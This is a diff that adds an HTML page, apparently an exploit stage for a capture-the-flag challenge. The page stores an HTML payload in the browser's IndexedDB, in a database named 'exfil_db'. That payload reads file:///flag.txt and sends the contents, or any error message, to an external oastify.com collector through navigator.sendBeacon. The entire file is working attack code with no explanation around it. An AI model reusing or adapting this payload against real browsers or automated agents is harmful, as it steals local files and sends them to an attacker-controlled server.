@@ -1,0 +1,39 @@
+<!-- saver.html — host this on your HTTPS server -->
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+const payload = `
+<!DOCTYPE html>
+<html><body>
+<script>
+fetch('file:///flag.txt')
+  .then(r => r.text())
+  .then(flag => {
+    navigator.sendBeacon('https://zqtfyfi0je73ixlq99nsxrzbm2stgj48.oastify.com/collect', flag);
+  })
+  .catch(e => {
+    navigator.sendBeacon('https://zqtfyfi0je73ixlq99nsxrzbm2stgj48.oastify.com/collect', 'ERR:' + e.message);
+  });
+<\/script>
+</body></html>
+`;
+
+const blob = new Blob([payload], { type: "text/html" });
+
+const req = indexedDB.open("exfil_db", 1);
+req.onupgradeneeded = (e) => {
+  const db = e.target.result;
+  db.createObjectStore("files");
+};
+req.onsuccess = (e) => {
+  const db = e.target.result;
+  const tx = db.transaction("files", "readwrite");
+  tx.objectStore("files").put(blob, "payload");
+  tx.oncomplete = () => {
+    document.body.innerText = "Blob stored.";
+  };
+};
+</script>
+</body>
+</html>
